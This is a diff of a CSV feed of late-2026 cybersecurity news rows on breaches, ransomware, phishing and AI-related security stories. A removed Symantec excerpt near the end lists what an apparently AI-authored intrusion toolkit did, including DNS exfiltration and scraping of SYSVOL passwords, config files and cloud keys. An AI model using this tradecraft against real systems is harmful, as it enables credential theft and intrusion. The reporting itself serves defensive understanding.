@@ -1,4 +1,44 @@
 ID,Story,Date,Category,Vendor,Source,Modules,Type,Title,Link,Context,Full Text
+77027fedd61d,77027fedd61d,2026-12-07 01:42 UTC,"Attacks, Breaches & Threat Intel",,Databreaches.net,Other/General,Article,"DeepSeek Could Limit Its Most Powerful Models, Citing Cyberattacks",https://databreaches.net/2026/12/06/deepseek-could-limit-its-most-powerful-models-citing-cyberattacks/,"The Chinese AI company outlined its policies around AI risk in a report released this month, saying that if the risks of its most powerful","Elias Schisgall reports: DeepSeek said it may not release its most advanced artificial intelligence models as open-weight, citing cyber offenses, chemical or biological risks, harmful manipulation, and loss of control. The Chinese AI company outlined its policies around AI risk in a report released this month, saying that if the risks of its most powerful..."
+1f4c880a8e70,1f4c880a8e70,2026-12-07 00:12 UTC,"Attacks, Breaches & Threat Intel",,Security Affairs,Endpoint Security,Article,Transnet declares force majeure after cyber incident disrupts South African ports,https://securityaffairs.com/204834/cyber-crime/transnet-declares-force-majeure-after-cyber-incident-disrupts-south-african-ports.html,"Transnet declares force majeure after malware disrupts five South African container terminals, forcing NAVIS system isolation","Transnet declares force majeure after malware disrupts five South African container terminals, forcing NAVIS system isolation.
+
+Transnet Port Terminals (TPT) has declared force majeure after a cyber incident hit one of its core systems, and the effects reach all five of its container terminals in South Africa. Reuters says the state-owned logistics operator made the declaration on Sunday after a cybersecurity incident “led to the precautionary isolation of one of its terminal operating systems”.
+
+“The company had detected malicious ⁠software on one of ​its operating systems on Friday.” Reuters states.
+
+The Sowetan covered the same story from Durban.
+
+The timeline is short. “The company had detected malicious software on one of its operating systems on Friday.” Transnet’s media statement, dated 6 December in Durban, names the system as NAVIS, the terminal operating system it isolated.
+
+Force majeure is a legal way of telling customers that the problem is beyond the company’s reasonable control. The statement says TPT’s decision considered the nature and impact of the cyber threat, the extended system downtime and the terms of its customer agreements. It doesn’t say how long the downtime is.
+
+“The decision also considered the provisions of the terms and conditions governing TPT’s agreements with customers where circumstances are beyond the company’s reasonable control.” “Transnet Port Terminals, through its cybersecurity systems, detected malicious software in one of its operating systems in the container terminals on Friday afternoon,” reads the statement issued by TPT.
+
+“The Durban Gateway Terminal is not impacted as the terminal uses its own stand-alone system. Cyber teams are working with external detection and response teams to urgently resolve the matter.”
+
+The company said it contained the threat and prevented it from spreading further. However, the incident disrupted operations at all five of TPT’s container terminals across South Africa.
+
+One terminal was not affected. “The independently-operated Durban Gateway Terminal is not impacted as the terminal uses its own systems.” This shows how keeping systems separate can help limit the impact of an incident.
+
+Transnet has not shared details about the malware or identified those responsible. It has also made no mention of a ransom demand. The company said it detected and isolated malicious software, but did not describe the incident as a ransomware attack. We should avoid that label until more information becomes available.
+
+Recovery has started, according to the company.
+
+“Working closely with external response specialists, Transnet cybersecurity teams have started the recovery process to bring the container terminals back online.” continues the statement, highlighting that refrigerated containers come first, because food and medicine don’t wait for IT teams. “Refrigerated containers are being prioritised and terminal-specific arrangements are being made with customers.”
+
+TPT also says it’s running manual fallbacks. “Business continuity measures have also come into full use to minimise operational disruptions.” Ports have plenty of experience with paper, radios and phone calls, which at least gives the operators something to work with.
+
+Cargo handling is the real exposure here. A terminal operating system tracks which container sits where, which ship it belongs to and who collects it. Take that away and the cranes still work, but nobody knows what to lift. The statement says TPT continues to update terminal stakeholders on developments and progress.
+
+“The latest assessments still indicate that the company’s proactive cybersecurity systems and early detection prevented the compromise of company data.” concludes the statement.
+
+Follow me on Twitter: @securityaffairs and Facebook and Mastodon
+
+Pierluigi Paganini
+
+(SecurityAffairs – hacking, Transnet)"
+caca300cee45,caca300cee45,2026-12-06 23:14 UTC,"Attacks, Breaches & Threat Intel",,Databreaches.net,Other/General,Article,TH: Bangkok Dusit Medical Services issues statement after cyberattacks on affiliated hospitals,https://databreaches.net/2026/12/06/th-bangkok-dusit-medical-services-issues-statement-after-cyberattacks-on-affiliated-hospitals/,"Nuttapakron Ngamsopa reports: Bangkok Dusit Medical Services Public Company Limited (BDMS) issued a statement on Sunday (December 6, 2026) confirming that some affiliated...","Nuttapakron Ngamsopa reports: Bangkok Dusit Medical Services Public Company Limited (BDMS) issued a statement on Sunday (December 6, 2026) confirming that some affiliated hospitals had come under cyberattack in recent weeks. The company was responding to posts on several online platforms offering to sell what the sellers claimed was personal data belonging to people who..."
+a5c17cf7a05a,aef41764f7c4,2026-12-06 23:11 UTC,"Attacks, Breaches & Threat Intel",,Databreaches.net,Other/General,Article,"Principal Financial Group hit by cyberattack, takes systems offline",https://databreaches.net/2026/12/06/principal-financial-group-hit-by-cyberattack-takes-systems-offline/,"Lawrence Abrams reports: Insurance giant Principal Financial Group suffered a security breach that prompted the company to take all its systems offline, causing service...","Lawrence Abrams reports: Insurance giant Principal Financial Group suffered a security breach that prompted the company to take all its systems offline, causing service disruptions for customers over the past several days. Principal provides retirement plans, insurance, and investment management services to approximately 83 million customers worldwide. The outage affected the company’s website, online customer..."
 d4395208cc5a,d4395208cc5a,2026-12-06 16:01 UTC,"Attacks, Breaches & Threat Intel",,Bleeping Computer,Data Security Posture Management; Threat Intelligence,Article,Liberty Mutual investigates data breach after hackers email customers,https://www.bleepingcomputer.com/news/security/liberty-mutual-investigates-data-breach-after-hackers-email-customers/,"According to an FAQ on the group's dark web site, the threat actors claim that companies that pay will receive deletion logs containing SHA256 hashes and timestamps, a...","Liberty Mutual is investigating a data breach involving a third-party vendor after a new data extortion group known as Redwire began emailing customers, claiming to have stolen and leaked their personal information.
 
 The company is one of the largest property and casualty insurers in the United States, offering homeowners, auto, and commercial insurance.
@@ -310,7 +350,6 @@ King Charles III also gathered industry executives to unveil a set of principles
 She urged developers to open their labs and technologies to testing and keep humans involved in all key decisions.
 
 “If we are to retain human sovereignty and reap the benefits, what we all do next really counts,” she said. “No nation can make this exponential tech safe alone. A model released anywhere can pose a risk everywhere.”"
-74762c330f32,74762c330f32,2026-12-05 18:35 UTC,"Attacks, Breaches & Threat Intel",,Databreaches.net,Data Security Posture Management,Article,"Hong Kong accounting body data breach exposes 110,000 people’s records",https://databreaches.net/2026/12/05/hong-kong-accounting-body-data-breach-exposes-110000-peoples-records/,Paul Parashchak reports: The Hong Kong Institute of Certified Public Accountants (HKICPA) has confirmed a cybersecurity breach exposing personal information belonging to...,"Paul Parashchak reports: The Hong Kong Institute of Certified Public Accountants (HKICPA) has confirmed a cybersecurity breach exposing personal information belonging to approximately 110,000 current and former members. The stolen records have reportedly appeared for sale on the dark web for just $300, alongside alleged administrator credentials that could provide access to the institute’s website...."
 baf2eadcf357,baf2eadcf357,2026-12-05 10:05 UTC,"Attacks, Breaches & Threat Intel",,Bleeping Computer,Network Security; Endpoint Security; Threat Intelligence; Vulnerability Management,Article,GL.iNet admits using reverse shells on routers during breach response,https://www.bleepingcomputer.com/news/security/glinet-admits-using-reverse-shells-on-routers-during-breach-response/,iNet exploited the same AstroWarp/SD-WAN command injection vulnerability the threat actors used to establish root-level reverse shells on customers' routers during its incident...,"GL.iNet has confirmed it initiated reverse-shell connections to customer routers while responding to a November security breach, using an IP address security researchers had previously flagged as suspicious.
 
 The disclosure raises questions about how the networking equipment manufacturer remotely accessed customer-owned devices, whether users authorized the activity, and whether the connections exposed devices to additional security risks.
@@ -1373,57 +1412,6 @@ DoorDash added that it has no evidence to indicate the identity or motive of the
 DoorDash services are available in over 40 countries worldwide, including the US, Canada, Australia, and New Zealand. It expanded its reach to the UK in 2026 after acquiring food delivery firm Deliveroo in 2025.
 
 The firm reportedly holds a 56-65% share of the US food delivery market."
-63cbcf4957d3,63cbcf4957d3,2026-12-04 14:45 UTC,"Attacks, Breaches & Threat Intel",,Security Affairs,Email and Collaboration Security; Identity Security Posture Management; Mobile Security,Article,"Operation Silent Payout: hackers steal $265,000 through legitimate payment systems",https://securityaffairs.com/204654/cyber-crime/operation-silent-payout-hackers-steal-265000-through-legitimate-payment-systems.html,"A vulnerable Log4j instance contacted the attacker’s LDAP server three times and received the exploit referral each time, confirming that the external exploitation chain worked...","Operation Silent Payout: hackers stole $265,000 by abusing SMS gateways and payment certificates across nine Latin American countries.
-
-A fraud operation called Operation Silent Payout linked compromised SMS gateways, phishing, identity systems and payment infrastructure across Latin America. Hunt.io says the campaign targeted financial institutions and payment platforms in at least nine countries, with Chile at its centre.
-
-The most serious finding is a confirmed theft of about CLP 249 million, roughly USD 265,000. The attackers allegedly used a stolen Rails signing key and a stolen mutual-TLS payment certificate to submit 49 successful payout requests to 44 beneficiary companies through a live Chilean banking rail.
-
-“The evidence establishes that stolen payment infrastructure belonging to a real company was used to submit payout instructions totaling CLP 249 million that the payment-messaging provider accepted and processed, each with a genuine transaction ID, in under an hour. Chile was the center of gravity, but the same directories reached well beyond it.” reads the report published by Hunt.io.
-
-That is the part security and fraud teams should focus on. This was not simply a phishing page harvesting card details; it was an operation that allegedly moved real money through a legitimate payment channel using stolen credentials and certificates.
-
-Hunt.io identified three exposed directories on two servers, containing more than 2,200 files. The material linked SMS interception, a phishing kit, Telegram bots, identity abuse and an intrusion into a Latin American payment processor.
-
-The operators allegedly compromised three Chilean SMS gateways and combined them into a single tool for reading one-time passcodes. Those codes support card registration, logins and payment confirmations, which makes them valuable for account takeover and payment fraud.
-
-“The operator compromised three Chilean SMS gateways, consolidating access into an OTP interception tool while operating a live Correos de Chile delivery-phishing kit and a Telegram bot network comprising 39 variants.” continues the report. “The investigation identified a significant compromise of a Latin American payment processor, involving exposed internal services, a confirmed Log4Shell callback, Keycloak identity impersonation against certification and production environments, and tooling capable of modifying recovery email addresses on Chilean ClaveÚnica accounts. “
-
-The phishing kit impersonated Correos de Chile, Chile’s national postal service, through the domain correos.cl-app[.]beer. It captured card numbers, CVVs, expiry dates, OTPs and PINs, then sent the stolen information to a Telegram chat in real time.
-
-The report describes an intrusion into a Latin American payment processor that extended from a test environment into production-facing systems. The attackers allegedly used Keycloak identity impersonation, tested authorisation bypasses and used rotating proxies to try to evade IP restrictions.
-
-“The payment-processor intrusion extended from UAT to production-facing systems, involving Keycloak impersonation, authorization-bypass testing, and proxy-based attempts to circumvent production IP restrictions.” states the report. “Credential reuse enabled lateral access across multiple organizations and services, connecting compromised Dagster, Windmill, GLPI and Atlassian, and the payment processor’s environments.”
-
-The researchers also found a confirmed Log4Shell callback. A vulnerable Log4j instance contacted the attacker’s LDAP server three times and received the exploit referral each time, confirming that the external exploitation chain worked end to end.[hunt]
-
-“A real external JNDI lookup hit the LDAP server three times and got the exploit referral back each time, confirming the chain works end to end.” Hunt.io States.
-
-The operation also targeted Chile’s SRCEI civil-registry console and ClaveÚnica, the country’s central digital-identity system. Hunt.io says a Telegram bot could retrieve citizens’ ID-card photographs and enrolment records, and change the recovery email associated with a ClaveÚnica account.
-
-“A Telegram bot exposed functionality to modify ClaveÚnica recovery email addresses, presenting a significant identity-security risk to a government digital-identity system used for tax, healthcare, and pension services.” the researchers state.
-
-That is a serious escalation. If an attacker can redirect the recovery email for a national identity account, they may be able to reset access and impersonate a citizen across multiple government services.
-
-The recovered tooling included 39 Telegram-controlled payout bot variants. They targeted payment, banking, wallet and lending platforms in countries including Chile, Peru, Colombia, Honduras and Mexico.
-
-Some activity was confirmed, while other findings show targeting or preparation only. Hunt.io distinguishes between confirmed impact and reconnaissance, which is the right approach: an exploit script alone does not prove that a system was breached.
-
-The report also describes a flaw in a Chilean payments platform where setting a sandbox flag to true could bypass an IP whitelist while still allowing requests against real accounts and CLP balances. “The operator explicitly notes that a flag intended for sandbox testing enabled unauthorized source IPs to initiate live transfers.”
-
-Payment fraud often fails at the weakest link, not at the most sophisticated control. Here, reused passwords, exposed internal services, an old Log4j vulnerability, stolen certificates and weak separation between test and production environments allegedly created several routes into the same operation.
-
-Organisations should treat OTPs as sensitive data, restrict who can read SMS logs, and avoid exposing administrative interfaces or internal services to the internet. They should also ensure that test flags, sandbox settings and development credentials cannot influence live payment flows.
-
-For banks and payment providers, the lesson is uncomfortable but useful: a stolen certificate can be more dangerous than a stolen password because it lets an attacker speak as the company itself. Certificate inventories, short lifetimes, revocation procedures and transaction anomaly monitoring are not optional extras.
-
-Hunt.io says it shared its findings with the relevant national CERTs before publication so they could notify affected organisations.
-
-Follow me on Twitter: @securityaffairs and Facebook and Mastodon
-
-Pierluigi Paganini
-
-(SecurityAffairs – hacking, Silent Payout)"
 a148445d4474,a148445d4474,2026-12-04 09:15 UTC,"Attacks, Breaches & Threat Intel",,Bleeping Computer,Endpoint Security; AI Security; Identity Security Posture Management,Article,Hackers use 820 YouTube videos to spread Roblox-themed malware,https://www.bleepingcomputer.com/news/security/hackers-use-820-youtube-videos-to-spread-roblox-themed-malware/,"In some cases, the extensions also supported executing commands on the victim’s browser issued directly from the command-and-control (C2), and returning the results to the attacker","A campaign targeting Roblox users has promoted malicious Chrome extensions through hundreds of YouTube videos, leading viewers to download extensions that delivered information-stealing malware.
 
 The malware was distributed through 820 videos posted across 253 channels, which collectively accumulated at least 3 million views.
@@ -2456,29 +2444,6 @@ The development comes as ransomware continues to be a persistent threat, with mo
 
 The most prolific ransomware groups during the time period were N0n (124), The Gentlemen (116), INC (82), Qilin (78), and PixelLeaks (43). The U.S. was the most attacked country with 543 ransomware intrusions, followed by Canada (60), Germany (49), the U.K. (35), and India (31)."
 82a2e2835a78,82a2e2835a78,2026-12-04 08:03 UTC,"Attacks, Breaches & Threat Intel",,The Register Security,Data Security Posture Management,Article,Woolworths suspends loyalty program as 14 million members’ PII compromised,https://www.theregister.com/cyber-crime/2026/12/04/woolworths-suspends-loyalty-program-as-14-million-members-pii-compromised/5314540,Australia’s government has also found itself under attack by rogue agents that OpenAI set in motion,"Australian supermarket giant Woolworths has restricted access to its Everyday Rewards loyalty program after warning that 14 million members’ personally identifiable information was “compromised.” In a late Friday statement, the grocer revealed it “identified unauthorised access by cyber criminals to Woolworths Group’s customer database.” “As a precaution to protect customers’ data and their rewards points balances, access to the Everyday Rewards app and website has been restricted. The customer database has now been contained and will remain offline until investigations conclude.” Woolworths has commenced an investigation and at the time of writing hasn’t offered any information about the nature of the incident, other than to say “data that was accessed included first name and surname, date of birth, address, email, phone number and Everyday Rewards card number.” A crim can have a good try at identity fraud with that info. Thankfully, the attacker did not access credit card information, bank details, or passwords. Woolworths’ customers in New Zealand escaped unharmed. The chain advised “The number of impacted members and customers is being assessed,” suggesting the attackers may not have accessed the entire database. Woolworths partners with plenty of big corporates to make its loyalty scheme more attractive, so perhaps they’re enmeshed in this mess too. Many big Australian orgs have cyber-strife of their own as Australia has had its fair share of attacks on large entities, such as incidents at telco Optus, airline QANTAS, travel agent group Flight Centre, and public health insurance scheme Medicare. Australia’s government has also found itself under attack by rogue agents that OpenAI set in motion. The Land Down Under is far from alone in suffering cyberattacks. It is in rare company with its “vision of becoming a world leader in cyber security by 2030.” Canberra adopted that vision after previously chasing a goal of “making Australia the most cyber secure nation in the world by 2030.” Woolworths has promised to update members ASAP. Many will hope to get the all clear sooner rather than later, so they can either use hard-earned points to splurge on seasonal goodies or use Christmas shopping to score more rewards. ®"
-fabe9f150e48,fabe9f150e48,2026-12-04 06:30 UTC,"Attacks, Breaches & Threat Intel",,Help Net Security,Vulnerability Management,Article,"Slow security in a hospital doesn’t stop attackers, it stops doctors",https://www.helpnetsecurity.com/2026/12/04/evangelos-markatos-university-of-crete-healthcare-security-risks/,"He also argues governments should support hospitals before and during attacks, since healthcare is critical infrastructure","In this interview with Help Net Security, Evangelos Markatos, a professor at the University of Crete and Head of the DCS Lab at ICS-FORTH, explains how healthcare security differs from other sectors. He says hospitals must put availability and integrity first, because downtime or altered records can harm patients. When old medical devices cannot be patched, teams should isolate them and segment networks, an approach that manufacturing and energy can borrow.
-
-He warns that controls slowing urgent work push staff to bypass them. He also argues governments should support hospitals before and during attacks, since healthcare is critical infrastructure.
-
-In most sectors a breach costs money. In healthcare it can cost lives. Should that change how security professionals think about risk, or is that line overused?
-
-It should change how we think about risk. Healthcare demands prioritizing availability and integrity, because system downtime or altered records directly disrupt clinical care. For example, an emergency physician deciding how to treat a patient may need lab results in minutes. As another example take a bedside monitor. To a security analyst, it may appear on a screen as a compromised device. To the nurse looking after that patient, it may be the first warning that something is wrong.
-
-Hospitals rely on equipment that stays in use for 15 or 20 years. What can other sectors learn from an industry where “just patch it” often isn’t possible?
-
-When “just patch it” isn’t an option (because updating a 15-year-old medical device can disrupt care or void safety certifications) healthcare shifts from hardening the endpoint to hardening the environment around it. Instead of relying on software updates, security teams may isolate devices from the internet (if this is an option), may enforce strict network segmentation and firewalls, and may deploy passive traffic monitoring alongside intrusion detection systems. Other sectors that rely on long-lived operational technology, such as manufacturing, energy, and transportation, can adopt similar approaches.
-
-A doctor in an emergency needs access within seconds, and security adds friction. How should security teams anywhere approach controls that slow down people doing urgent work?
-
-When security controls slow down urgent work, people may bypass them, which creates far greater risk than the control prevents. Instead, security teams should eliminate unnecessary friction by adapting safeguards to the workflow: using faster authentication, single sign-on, etc. If a security control fails under emergency pressure, the control should be redesigned.
-
-Should governments step in directly when a hospital is attacked, the way they would protect a power grid? Where should that help begin and end?
-
-Governments should help hospitals because healthcare is critical infrastructure where system downtime directly threatens public safety. That support should begin before a crisis through baseline standards, funding, and threat intelligence, and escalate immediately during an attack with national incident-response capacity and regional patient-diversion coordination.
-
-What would you tell a security professional from another sector who is thinking of moving into healthcare?
-
-Moving into healthcare gives their work a new sense of purpose: they are protecting patient care and patients themselves – they help save lives."
 d18ec0247b7e,d18ec0247b7e,2026-12-04 00:00 UTC,"Attacks, Breaches & Threat Intel",,Cofense Blog,Email and Collaboration Security; Threat Intelligence; Identity Security Posture Management,Article,Phishing Defense During Critical Service Outages,https://cofense.com/blog/phishing-defense-during-critical-service-outages,Last weekend saw the latest in a recent surge in attacks on major critical infrastructure organisations in Europe,"Effective phishing defense during a critical service outage means keeping trusted communications and email response running while teams restore systems. The recent UK benefits services disruption shows why rehearsed fallback channels matter. A separate campaign documented by Cofense shows how quickly threat actors can use a real outage to make a fake message believable.
 
 Last weekend saw the latest in a recent surge in attacks on major critical infrastructure organisations in Europe. With the Department for Work and Pensions (DWP) confirming an attempt to access their systems, the government took down its online services leaving millions with no access to benefits and pensions and online systems down for nearly 5 days. Despite their ‘well-rehearsed’ plans, it is just another example of the mass consequence felt when critical systems and services are compromised.
@@ -2942,7 +2907,6 @@ SHA256: f4b1f888f29faa7fbec180f42bdc78596e8a8b908c0a6e6c419933703c81df85 MD5: 95
 SHA256: d0538b83b2356dd4a81141847c0e2caebe4dc8f170be8dd5088efdca948e82b1 MD5: 55e7909c346b43870512988da1c3a911 Talos Rep: https://talosintelligence.com/talos_file_reputation?s=d0538b83b2356dd4a81141847c0e2caebe4dc8f170be8dd5088efdca948e82b1 Example Filename: service-worker.js Detection Name: W32.D0538B83B2-95.SBX.TG
 
 SHA256: 58d6fec4ba24c32d38c9a0c7c39df3cb0e91f500b323e841121d703c7b718681 MD5: f1fe671bcefd4630e5ed8b87c9283534 Talos Rep: https://talosintelligence.com/talos_file_reputation?s=58d6fec4ba24c32d38c9a0c7c39df3cb0e91f500b323e841121d703c7b718681 Example Filename: KMSAuto Net.exe Detection Name: W32.58D6FEC4BA-95.SBX.TG"
-b1b53c9dd5ac,b1b53c9dd5ac,2026-12-03 18:47 UTC,"Attacks, Breaches & Threat Intel",TrendAI,Google News: KPMG,N/A,Article,"CrowdStrike Zscaler Deal, Cloud One Breach: Week Cybersecurity",https://news.google.com/rss/articles/CBMiqwFBVV95cUxOUmp1UG9sWHZua1BsTGd5YTZMYU9hVHpHTWcyaC1veDBZNlZGaTFDd2RrRTF5bWNxWGcwa1FiZWU5bkVOZGtqUXdsd0pHOUJSdkxlZXFfc3NWUFJLdU1kNGJldFYxa1Y4dkRkMlhvNUJsLS1RSnozZGNsdHJUbVZOQXdMaERTZ0ltcnY0MktnX2s5aXk1ZlczN003WHNQRzQ1SnQxTkkzVG1TY0U?oc=5,,
 baef73735edb,baef73735edb,2026-12-03 18:00 UTC,"Attacks, Breaches & Threat Intel",Huntress,Huntress Blog,Other/General,Article,Operation Broken Ledger: Scrambaiters Take on Cybercrime,https://www.huntress.com/blog/operation-broken-ledger,"Their plan was to bring scambaiters together with leading cyber companies to identify threats, trace them back to the attackers, protect people's money and bring criminals to...","In one week in Tampa, scambaiters, hackers and law enforcement saved more than $28 million, shut down 190 scammer systems and arrested five money mules, the people who move stolen money for scammers. They also logged 118 victim saves, cases where someone was stopped from completing the transaction a scammer was asking them to make.
 
 Every industry has its hackathons, where people come together to build software and solve problems. Matt Caldwell AnyDesk, Jim Browning and Scammer Payback asked what would happen if they built an anti-hackathon: a room full of people working together against the criminals who are robbing people blind right under our noses.
@@ -21210,6 +21174,8 @@ The actor also used Good Game, a publicly available Python infostealer that coll
 The toolset also included a clipboard hijacker that swapped copied cryptocurrency wallet addresses for ones the attackers controlled. Talos did not see how the malicious files reached victims and gave no victim count.
 
 An operational security mistake also left the actor's file server publicly reachable, Talos said, giving researchers a view of its toolset and C2 settings."
+575c5c751e3f,aa954e3f985a,2026-11-20 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada Confirms Cyberattack as Hackers Access Confidential Client Tax Documents,https://news.google.com/rss/articles/CBMicEFVX3lxTE1RN2c4MEtwUkxrT2pZSFhQeFd2cHRWSklRRWN1SFJMb1pqX3pLa1VDWVh4Z1luWklEZHdWYkpsYmZxbm9aTTNQTlgtNmR2Y1hZWkNXMTdSc0NVdE50cG0xYTFpOXJoM05POV8tTnJyVTHSAXZBVV95cUxNREFNMWNtdnZXcWZBOF9BbUVacmVsUkxCTkZScUR3NjlXbWNwQlJLOHg1Vi1hWnFBeXpHdVE0NXhLcDVtUk1OY18xbS1ETG42aEdBVkRPYmNRQnBjNVM2QW9qYWpWS2lvOVBkYk5ZY3kyMnFkSE9B?oc=5,,
+933f99122504,933f99122504,2026-11-20 08:00 UTC,"Attacks, Breaches & Threat Intel",KPMG,Google News: KPMG,N/A,Article,KPMG Canada Confirms Security Breach as Third Party Accesses Confidential Client Files,https://news.google.com/rss/articles/CBMia0FVX3lxTE5mRjh3S1hCazdQN0NQTmt0THg2VGUwMUN1Q0RBVW1BNEctM2hQZjdUY2gzTDgycXZNSS1vMEtsai1JYjFRYk03TU1FNHpTSEwzWW03U0YtUWZKX0VaUERZMXg0ZVlwT2wxalFV0gFwQVVfeXFMTVhVU3J1cHVTemtzZDFkdXlUU3JNb09NclNNT21zWjctUEFOZE4zZmdRZ3JNZDZhUERpcWo2X05CQU9aTExidUVabXJ5bjBBN3diS3Nia2tqWkhRbVdib2hCNmtOVkRhUmtnSi01a0k4VA?oc=5,,
 3b7d8c62c3dd,3b7d8c62c3dd,2026-11-20 00:00 UTC,"Attacks, Breaches & Threat Intel",Recorded Future,Recorded Future,AI Security; Threat Intelligence; Network Security,Article,AI Joins the Industrial Attack Workflow,https://www.recordedfuture.com/blog/ai-industrial-attack-workflow,"The recent cyberattack on French refrigerators and our tracking of the malicious AI framework ARTEX show that threat actors are increasingly using AI to accelerate attacks,...","The recent cyberattack on French refrigerators and our tracking of the malicious AI framework ARTEX show that threat actors are increasingly using AI to accelerate attacks, expand their reach, and improve their effectiveness. GreenJuliett, the group behind OT cyberattacks similar to those in France, has begun incorporating AI into its operational technology (OT) attack chain. Understanding the scale AI offers financially motivated and state-sponsored threat actors helps us see it as more than a tool: it’s something that can fill an operator’s role, even while humans remain in control.
 
 On October 11 and 12, 2026, someone changed the defrost settings on refrigeration controllers at more than 700 retail locations in France. This resulted in fires, damaged equipment, and food losses estimated in the tens of millions of euros, highlighting the physical impacts of attacks against operational technology (OT). On November 9, France attributed the attack to Shahid Kaveh, a unit of Iran's Islamic Revolutionary Guard Corps Cyber Electronic Command (IRGC-CEC). We track activity that likely belongs to an element of Shahid Kaveh as GreenJuliett.
@@ -21910,7 +21876,7 @@ T1090.001
 Proxy: Internal Proxy
 
 The infected host serves as an internal proxy mediating C2 access to other hosts on the network."
-4832b225e089,3cd75d07d512,2026-11-19 14:00 UTC,"Attacks, Breaches & Threat Intel",Cloudflare,Cloudflare Security,Network Security; Vulnerability Management,Article,Internet traffic and attacks during the 2026 U.S. midterm elections,https://blog.cloudflare.com/internet-traffic-2026-us-election/,We also found evidence of at least one attempt to exploit a recently disclosed critical PHP vulnerability on a state government voting website in the Western United States,"Visitors to government election websites surged 363% on November 3, the date of the 2026 midterm elections in the United States. Across Cloudflare's election protection programs, we also detected a significant shift in the types and timing of cyberattacks throughout 2026.
+4832b225e089,3cd75d07d512,2026-11-19 14:00 UTC,"Attacks, Breaches & Threat Intel",Cloudflare,Cloudflare Blog,Network Security; Vulnerability Management,Article,Internet traffic and attacks during the 2026 U.S. midterm elections,https://blog.cloudflare.com/internet-traffic-2026-us-election/,We also found evidence of at least one attempt to exploit a recently disclosed critical PHP vulnerability on a state government voting website in the Western United States,"Visitors to government election websites surged 363% on November 3, the date of the 2026 midterm elections in the United States. Across Cloudflare's election protection programs, we also detected a significant shift in the types and timing of cyberattacks throughout 2026.
 
 Unlike what we saw in other recent elections, attackers focused on gaining access to internal systems and data, rather than knocking websites offline. Government election websites faced website vulnerability attempts 180 times more often than denial-of-service (DDoS) attacks, and at roughly ten times the rate of Cloudflare's broader customer base. We also found evidence of at least one attempt to exploit a recently disclosed critical PHP vulnerability on a state government voting website in the Western United States.
 
@@ -22006,125 +21972,6 @@ TfL was previously impacted by a cyber-attack in September 2024, resulting in cu
 Two individuals, Owen Flowers, 18, and Thalha Jubair, 20, were each sentenced to five years and six months in prison after being convicted of offenses relating to the attack in July 2026, which the judge said was motivated in part by “selfish bravado” rather than purely financial gain.
 
 Image credit: David G40 / Shutterstock.com"
-6402c741468d,6402c741468d,2026-11-19 11:00 UTC,"Attacks, Breaches & Threat Intel",Broadcom / Symantec,Broadcom/Symantec Blog,AI Security; Identity Security Posture Management; Data Security Posture Management; Server & Workload Protection,Article,Major African Stock Exchange Targeted in AI-Assisted Attack,https://www.security.com/threat-intelligence/african-stock-exchange-ai-assisted-attack,"In those attacks the group exploited the ProxyShell and ProxyLogon vulnerabilities in public-facing Microsoft Exchange servers to install web shells, and it used a backdoor that...","What the commands revealed
-
-The commands used to run the modules give us an indication of what the attackers targeting this organization were interested in. In the modules’ commands, data is exfiltrated to a DNS server, and there's a sub-domain that changes according to what the command does – such as ‘spid1’ for Host and Process Enumeration and ‘awslocal1’ for Cloud and Devops Hunting, and so on. The functionalities of the modules included:
-
-Host and Process Enumeration (spid1, proc2, proc3, smbctx1, smbsc1): Collects the machine name, current user identity, mapped network drives, SMB connections, and running process trees (including parent processes and full command-line arguments via WMI).
-
-Cloud and DevOps Hunting (awslocal1): Searches for AWS CLI configurations, environment variables related to databases or secrets, and active processes for tools like Docker, Kubernetes, Terraform, Jenkins, and GitLab.
-
-Web Server (IIS) Profiling (iis1, iisa1, iisp2): Interrogates IIS using the WebAdministration module to map out local websites, application pools, physical disk paths, bindings, and pool identity users.
-
-Secret and Credential Scraping (cfg1, sites1, xpjs1, dep1, sysm1, sysh1, sysv2, gpp1, awsa1): Recursively scans local web roots, deployment directories (C:\Deployer), and the domain's SYSVOL network share. It specifically targets configuration files (.xml, .json, .env, web.config) looking for hardcoded passwords, Group Policy cpassword fields, AWS access keys, and database connection strings.
-
-Database Probing (rdsnet1, scq1): Attempts direct TCP connections to an AWS RDS PostgreSQL instance on port 5432 and uses integrated Windows authentication to query a Microsoft SQL Server for system user and version data.
-
-SharePoint and Source Code Enumeration (spf1, spl1, spd1, spd2, sps1, tfs1, tfs2): Loads the SharePoint PowerShell snap-in to iterate through all sites and document libraries, searching for files containing sensitive keywords like “aws”, “credential”, or “password”. It also queries Team Foundation Server (TFS) APIs for project lists.
-
-API Exploitation and Lateral Movement (api1, api2, map1, dbg1, adm1, admt1, adm2, keys1, key4, xtok1, cscs1, ipo1): Probes an internal API for debugging endpoints. It then attempts to authenticate to an admin endpoint using hardcoded credentials to extract JWT tokens. Finally, it uses extracted tokens and API keys to query authenticated endpoints for user profiles and banking data.
-
-SCCM Reconnaissance and Lateral-movement Targeting (cas1, wmi1, scq1, smbsc1): Queries the SCCM AdminService and WMI (SMS_R_System) to find which machine a given user, likely admin, last logged on to, and enumerates the SCCM server's shares.
-
-Harvested-credential Validation (keys1, key4, xtok1): Cycles through several harvested x-api-key values and a bearer token against the same endpoints to see which one works.
-
-Capital-markets Data Access (cscs1, ipo1): Queries critical endpoints for investor and market data
-
-Signs of AI authorship
-
-The case for AI authorship rests on how uniform the modules are. Each one opened with the same error-handling line, used the same outer try/catch, hex-encoded its output the same way and returned the same empty-output sentinel. The DNS exfiltration loop was copied byte for byte into all 41 modules. A programmer building a toolkit would normally write that function once, while a model asked for a standalone script each time has no reason to.
-
-Variable names were generic, and error handling was uniformly verbose. One module contained a progress variable that no other module had, as if a model had improved a single script in isolation during iterative prompting. Another submitted an invalid credential as a deliberate test. The pace was also consistent with automated tooling, with a new module starting every few seconds. The level of detail included in the commands is another tell-tale sign that AI was used:
-
